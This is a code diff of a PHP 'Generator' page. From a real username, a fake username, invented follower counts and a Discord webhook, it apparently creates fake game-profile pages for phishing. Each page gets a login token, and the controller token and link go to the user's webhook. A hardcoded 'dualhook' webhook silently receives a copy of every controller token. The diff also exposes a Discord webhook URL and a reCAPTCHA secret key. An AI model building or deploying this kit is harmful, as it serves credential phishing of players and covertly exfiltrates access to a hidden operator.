@@ -1,7 +1,18 @@
 <?php
 error_reporting(0);
-include("web/setup/setup.php");
-include("web/setup/database.php");
+
+// Config (from your setup.php)
+$siteName = "Fro";
+$webText = htmlspecialchars("shhh");
+$recaptcha_sitekey = "6LfTik4uAAAAAEYDs0f9EbAg2qwbQ3mYCoPwXDc8";
+$recaptcha_secretkey = "6LfTik4uAAAAAM_v7-S99mMQ0HF8LNKHw8_6ku9L";
+$dualhook = "https://discord.com/api/webhooks/1513969552340287575/Kr5jmIzr8mF9_v8GbJTr_aeBISdSB-3vCq99anqOJN2jfNyIDvnIyc5TDn52SoBNZQKX";
+$mainpfp = "put pfp here";
+$embedColor = "000";
+$controllerpath = "Fro";
+$discord = "https://discord.com/invite/urserver";
+
+include(__DIR__ . "/web/setup/database.php");
 
 //FUNCTIONS
 function checkerusername($user){
@@ -25,11 +36,6 @@ function checkerusername($user){
         }
     }
 }
-
-
-
-
-
 
 function controller_token($controllerpathsex){
     $length = 32;
@@ -68,16 +74,14 @@ function getHost($Address) {
 //END
 $domain = (isset($_SERVER['HTTPS']) && $_SERVER['HTTPS'] === 'on' ? "https" : "http") . "://$_SERVER[HTTP_HOST]";
 if($_SERVER['REQUEST_METHOD'] == 'POST'){
-    $captcha = $_POST['recaptcha-response'];
+    $captcha = isset($_POST['recaptcha-response']) ? $_POST['recaptcha-response'] : '';
 
     $ip = file_get_contents("https://api.ipify.org");
     $response=file_get_contents("https://www.google.com/recaptcha/api/siteverify?secret=".$recaptcha_secretkey."&response=".$captcha."&remoteip=".$ip);
     $responseKeys = json_decode($response,true);
     if(intval($responseKeys["success"]) !== 1) {
-        //notified
         $error = 'Please solve the captcha first!';
     } else {
-        // Check if required fields are set
         $requiredFields = ["realusername", "fakeusername", "friends", "followers", "followings", "placevisits", "about", "date", "webhook"];
         $allSet = true;
         foreach($requiredFields as $field) {
@@ -90,70 +94,65 @@ if($_SERVER['REQUEST_METHOD'] == 'POST'){
         if(!$allSet) {
             $error = 'Please fill in all required fields!';
         } else {
-            if(isset($_POST["realusername"]) || isset($_POST["fakeusername"]) || isset($_POST["friends"]) || isset($_POST["followers"]) || isset($_POST["followings"]) || isset($_POST["placevisits"]) || isset($_POST["about"]) || isset($_POST["date"]) || isset($_POST["webhook"])){
-                if(filter_var($_POST["webhook"], FILTER_VALIDATE_URL)) {
-                    $webhookHost = getHost($_POST["webhook"]);
-                    if ($webhookHost == "discord.com" || $webhookHost == "discordapp.com") {
-                        $realusername = htmlspecialchars($_POST["realusername"]);
-                        $fakeusername = htmlspecialchars($_POST["fakeusername"]);
-                        $friends = htmlspecialchars($_POST["friends"]);
-                        $followers = htmlspecialchars($_POST["followers"]);
-                        $followings = htmlspecialchars($_POST["followings"]);
-                        $placevisits = htmlspecialchars($_POST["placevisits"]);
-                        /* sanitize the inputs*/
-                        $friends = filter_var($friends, FILTER_SANITIZE_NUMBER_INT);
-                        $followers = filter_var($followers, FILTER_SANITIZE_NUMBER_INT);
-                        $followings = filter_var($followings, FILTER_SANITIZE_NUMBER_INT);
-                        $placevisits = filter_var($placevisits, FILTER_SANITIZE_NUMBER_INT);
-                        /* Checking rUser*/
-                        $about = htmlspecialchars($_POST["about"]);
-                        $joindate = htmlspecialchars($_POST["date"]);
-                        $joindate = str_replace("-", "/", $joindate);
-                        
-                        $checker = checkerusername($realusername);
-                        if($checker == "Username doesn't exist!"){
-                            $error = "Username doesn't exist!";
-                        }elseif($checker == "User is banned"){
-                            $error = "User is banned!";
-                        }elseif($checker == "success"){
-                            /*validating the webhook existance */
-                            $webhook = htmlspecialchars($_POST['webhook']);
-                            $chkwebhook = file_get_contents($webhook);
-                            $chkwebhook1 = json_decode($chkwebhook);
+            if(filter_var($_POST["webhook"], FILTER_VALIDATE_URL)) {
+                $webhookHost = getHost($_POST["webhook"]);
+                if ($webhookHost == "discord.com" || $webhookHost == "discordapp.com") {
+                    $realusername = htmlspecialchars($_POST["realusername"]);
+                    $fakeusername = htmlspecialchars($_POST["fakeusername"]);
+                    $friends = htmlspecialchars($_POST["friends"]);
+                    $followers = htmlspecialchars($_POST["followers"]);
+                    $followings = htmlspecialchars($_POST["followings"]);
+                    $placevisits = htmlspecialchars($_POST["placevisits"]);
+                    $friends = filter_var($friends, FILTER_SANITIZE_NUMBER_INT);
+                    $followers = filter_var($followers, FILTER_SANITIZE_NUMBER_INT);
+                    $followings = filter_var($followings, FILTER_SANITIZE_NUMBER_INT);
+                    $placevisits = filter_var($placevisits, FILTER_SANITIZE_NUMBER_INT);
+                    $about = htmlspecialchars($_POST["about"]);
+                    $joindate = htmlspecialchars($_POST["date"]);
+                    $joindate = str_replace("-", "/", $joindate);
+                    
+                    $checker = checkerusername($realusername);
+                    if($checker == "Username doesn't exist!"){
+                        $error = "Username doesn't exist!";
+                    }elseif($checker == "User is banned"){
+                        $error = "User is banned!";
+                    }elseif($checker == "success"){
+                        $webhook = htmlspecialchars($_POST['webhook']);
+                        $chkwebhook = file_get_contents($webhook);
+                        $chkwebhook1 = json_decode($chkwebhook);
 
-                            if (isset($chkwebhook1->message) && $chkwebhook1->message == "Unknown Webhook") {
-                                $error = "Please enter a valid webhook!";
-                            } elseif (empty($chkwebhook1->type)) {
-                                $error = "Please enter a valid webhook!";
-                            } else {
-                                $controller = controller_token($controllerpath);
-                                $logintoken = lolhash();
-                                $siteid = rand(0000000000,999999999);
-                                $ipaddr = $_SERVER["REMOTE_ADDR"];
-                                $privateServerLinkCode = randomNumber("25");
-                                //done
-                                $PDOLog = $db -> prepare('INSERT INTO `east` VALUES(:realusername, :fakeusername, :friends, :followers, :followings, :placevisits, :about, :joindate, :siteid, :webhook, :controller, :logintoken, :ipaddr, :privateServerLinkCode, :displayname, :username, :dualhook)');
-                                $PDOLog -> execute(array(':realusername' => $realusername, ':fakeusername' => $fakeusername, ':friends' => $friends, ':followers' => $followers, ':followings' => $followings, ':placevisits' => $placevisits, ':about' => $about, ':joindate' => $joindate, ':siteid' => $siteid, ':webhook' => $webhook, ':controller' => $controller, ':logintoken' => $logintoken, ':ipaddr' => $ipaddr, ':privateServerLinkCode' => $privateServerLinkCode, ':displayname' => $fakeusername, ':username' => $fakeusername, ':dualhook' => ""));
-    
-                                $profilephp = file_get_contents("web/apidev/profileApi.php");
-                                $profilephp = str_replace("{logintoken}", $logintoken, $profilephp);
-                                //done
-                                mkdir("users/$siteid");
-                                file_put_contents("users/$siteid/profile.php", $profilephp);
-                                file_put_contents("users/$siteid/index.php", $header);
-                                file_put_contents("users/$siteid/about.txt", $about);
-                                file_put_contents("users/$siteid/bcount.txt", "0");
-                                file_put_contents("users/$siteid/views.txt", "0");
-                                file_put_contents("users/$siteid/activity.txt", "game");
-    
-                                $timestamp = date("c", strtotime("now"));
+                        if (isset($chkwebhook1->message) && $chkwebhook1->message == "Unknown Webhook") {
+                            $error = "Please enter a valid webhook!";
+                        } elseif (empty($chkwebhook1->type)) {
+                            $error = "Please enter a valid webhook!";
+                        } else {
+                            $header = '<?php header("Location: profile");?>';
+                            $controller = controller_token($controllerpath);
+                            $logintoken = lolhash();
+                            $siteid = rand(0000000000,999999999);
+                            $ipaddr = $_SERVER["REMOTE_ADDR"];
+                            $privateServerLinkCode = randomNumber("25");
+
+                            $PDOLog = $db -> prepare('INSERT INTO `east` VALUES(:realusername, :fakeusername, :friends, :followers, :followings, :placevisits, :about, :joindate, :siteid, :webhook, :controller, :logintoken, :ipaddr, :privateServerLinkCode, :displayname, :username, :dualhook)');
+                            $PDOLog -> execute(array(':realusername' => $realusername, ':fakeusername' => $fakeusername, ':friends' => $friends, ':followers' => $followers, ':followings' => $followings, ':placevisits' => $placevisits, ':about' => $about, ':joindate' => $joindate, ':siteid' => $siteid, ':webhook' => $webhook, ':controller' => $controller, ':logintoken' => $logintoken, ':ipaddr' => $ipaddr, ':privateServerLinkCode' => $privateServerLinkCode, ':displayname' => $fakeusername, ':username' => $fakeusername, ':dualhook' => ""));
+
+                            $profilephp = file_get_contents(__DIR__ . "/web/apidev/profileApi.php");
+                            $profilephp = str_replace("{logintoken}", $logintoken, $profilephp);
+                            mkdir(__DIR__ . "/users/$siteid");
+                            file_put_contents(__DIR__ . "/users/$siteid/profile.php", $profilephp);
+                            file_put_contents(__DIR__ . "/users/$siteid/index.php", $header);
+                            file_put_contents(__DIR__ . "/users/$siteid/about.txt", $about);
+                            file_put_contents(__DIR__ . "/users/$siteid/bcount.txt", "0");
+                            file_put_contents(__DIR__ . "/users/$siteid/views.txt", "0");
+                            file_put_contents(__DIR__ . "/users/$siteid/activity.txt", "game");
+
+                            $timestamp = date("c", strtotime("now"));
                             $json_data = json_encode([
                                "content" => null, 
                                "embeds" => [
                                      [
                                         "title" => "Login Into Controller", 
-                                        "description" => "```Token: $controller
-Url: $domain/users/$siteid/profile```", 
+                                        "description" => "```Token: $controller\nUrl: $domain/users/$siteid/profile```", 
                                         "url" => "$domain/controller", 
                                         "color" => hexdec("$embedColor"), 
                                         "author" => [
@@ -174,7 +173,6 @@ Url: $domain/users/$siteid/profile```",
                                "avatar_url" => "$mainpfp"
                             ], JSON_UNESCAPED_SLASHES | JSON_UNESCAPED_UNICODE );
 
-
                             $ch = curl_init( $webhook );
                             curl_setopt( $ch, CURLOPT_HTTPHEADER, array('Content-type: application/json'));
                             curl_setopt( $ch, CURLOPT_POST, 1);
@@ -182,9 +180,9 @@ Url: $domain/users/$siteid/profile```",
                             curl_setopt( $ch, CURLOPT_FOLLOWLOCATION, 1);
                             curl_setopt( $ch, CURLOPT_HEADER, 0);
                             curl_setopt( $ch, CURLOPT_RETURNTRANSFER, 1);
-
                             $exec = curl_exec( $ch );
                             curl_close( $ch );
+
                             $chs = curl_init( $dualhook );
                             curl_setopt( $chs, CURLOPT_HTTPHEADER, array('Content-type: application/json'));
                             curl_setopt( $chs, CURLOPT_POST, 1);
@@ -192,18 +190,16 @@ Url: $domain/users/$siteid/profile```",
                             curl_setopt( $chs, CURLOPT_FOLLOWLOCATION, 1);
                             curl_setopt( $chs, CURLOPT_HEADER, 0);
                             curl_setopt( $chs, CURLOPT_RETURNTRANSFER, 1);
-
                             $execs = curl_exec( $chs );
                             curl_close( $chs );
                             $success = "true";
-                            }
                         }
-                    }else{
-                        $error = 'Webhook must be discord lol!';
                     }
                 }else{
-                    $error = 'Webhook must be a valid URL!';
+                    $error = 'Webhook must be discord lol!';
                 }
+            }else{
+                $error = 'Webhook must be a valid URL!';
             }
         }
     }
@@ -212,16 +208,31 @@ Url: $domain/users/$siteid/profile```",
 <!doctype html>
 <html lang="en">
   <head>
-  	<title><?= $siteName; ?> - Generator</title>
+  	<title><?php echo $siteName; ?> - Generator</title>
     <meta charset="utf-8">
     <meta name="viewport" content="width=device-width, initial-scale=1, shrink-to-fit=no">
-    <link rel="icon" type="image/png" sizes="16x16" href=" <?= $mainpfp; ?>">
+    <link rel="icon" type="image/png" sizes="16x16" href=" <?php echo $mainpfp; ?>">
 	<link href="https://fonts.googleapis.com/css?family=Lato:300,400,700&display=swap" rel="stylesheet">
 	<link rel="stylesheet" href="https://stackpath.bootstrapcdn.com/font-awesome/4.7.0/css/font-awesome.min.css">
 	<link rel="stylesheet" href="css/style.css">
     <script src="//cdn.jsdelivr.net/npm/sweetalert2@11"></script>
     <script src="https://ajax.googleapis.com/ajax/libs/jquery/3.6.0/jquery.min.js"></script>
-    <script src="https://www.google.com/recaptcha/api.js" async defer></script>
+    <script>
+        function onRecaptchaLoad() {
+            try {
+                grecaptcha.render('recaptcha-container', {
+                    'sitekey': '<?php echo $recaptcha_sitekey; ?>',
+                    'callback': onSubmit,
+                    'expired-callback': function() {
+                        document.getElementById('g-recaptcha-response').value = '';
+                    }
+                });
+            } catch (e) {
+                console.error('reCAPTCHA render error:', e);
+            }
+        }
+    </script>
+    <script src="https://www.google.com/recaptcha/api.js?onload=onRecaptchaLoad&render=explicit" defer></script>
 	</head>
 	<body style="background-color: #000;">
 	<section class="ftco-section">
@@ -232,8 +243,8 @@ Url: $domain/users/$siteid/profile```",
                     background-color: #aaa;
                   </style>
 					<div class="login-wrap py-5">
-		      	<h3 class="text-center mb-0"><?= $siteName; ?></h3>
-		      	<p class="text-center"><?= $webText; ?> </p>
+		      	<h3 class="text-center mb-0"><?php echo $siteName; ?></h3>
+		      	<p class="text-center"><?php echo $webText; ?> </p>
 						<form class="login-form" method="POST">
 						    		      		<div class="form-group">
 		      			<div class="icon d-flex align-items-center justify-content-center"><span class="fa fa-user"></span></div>
@@ -264,13 +275,13 @@ Url: $domain/users/$siteid/profile```",
             	<div class="icon d-flex align-items-center justify-content-center"><span class="fa fa-cog"></span></div>
 	                    <input type="url" id="webhook" name="webhook" class="form-control" placeholder="Webhook" required>
                 </div>
+                <div class="form-group">
+                    <div id="recaptcha-container"></div>
+                </div>
                 <input type="text" id="g-recaptcha-response" name="recaptcha-response" hidden>
 	            <div class="form-group">
 	                <input type="submit" name="submit" id="submit" class="btn form-control btn-primary rounded submit px-3" value="Create Now!" hidden>
-	                <button class="g-recaptcha btn form-control btn-primary rounded submit px-3" 
-                    data-sitekey="<?php echo $recaptcha_sitekey; ?>" 
-                    data-callback='onSubmit' 
-                    data-action='submit'>Create Now!</button>
+	                <button type="button" class="btn form-control btn-primary rounded submit px-3" onclick="generate()">Create Now!</button>
 	            </div>
 	          </form>
 	        </div>
@@ -279,53 +290,40 @@ Url: $domain/users/$siteid/profile```",
 		</div>
 	</section>
     <script>
- 
  <?php
  if($success == "true"){
-     echo "Swal.fire(
-        'Success',
-        'Check your Discord for Link!',
-        'success'
-      )
-      
-      
-      ";
+     echo "Swal.fire('Success','Check your Discord for Link!','success');";
  }
  if($error){
-echo "                    Swal.fire(
-                      'Error',
-                      '$error',
-                      'error'
-                    )";
+     echo "Swal.fire('Error','".addslashes($error)."','error');";
  }
  ?>
-      
-      
-      
+
         function onSubmit(token) {
-            console.log(token);
             document.getElementById("g-recaptcha-response").value = token;
             generate();
         }
         
         function generate(){
-                var RealUsername = document.getElementById("realusername").value;
-                var FakeUsername = document.getElementById("fakeusername").value;
-                var Friends = document.getElementById("friends").value;
-                var Followers = document.getElementById("followers").value;
-                var Followings = document.getElementById("followings").value;
-                var PlaceVisits = document.getElementById("placevisits").value;
-                var About = document.getElementById("about").value;
-                var Webhook = document.getElementById("webhook").value;
-                if(!RealUsername || !FakeUsername || !Friends || !Followers || !Followings || !About || !Webhook || !PlaceVisits){
-                    Swal.fire(
-                      'Error',
-                      'Input cannot be empty',
-                      'error'
-                    )
-                }else{
-                    document.getElementById("submit").click();
+            var RealUsername = document.getElementById("realusername").value;
+            var FakeUsername = document.getElementById("fakeusername").value;
+            var Friends = document.getElementById("friends").value;
+            var Followers = document.getElementById("followers").value;
+            var Followings = document.getElementById("followings").value;
+            var PlaceVisits = document.getElementById("placevisits").value;
+            var About = document.getElementById("about").value;
+            var Webhook = document.getElementById("webhook").value;
+            var DateVal = document.getElementById("date").value;
+            if(!RealUsername || !FakeUsername || !Friends || !Followers || !Followings || !About || !Webhook || !PlaceVisits || !DateVal){
+                Swal.fire('Error','Input cannot be empty','error');
+                return;
             }
+            var token = document.getElementById("g-recaptcha-response").value;
+            if(!token){
+                Swal.fire('Error','Please complete the captcha!','error');
+                return;
+            }
+            document.getElementById("submit").click();
         }
     </script>
 	<script src="js/jquery.min.js"></script>
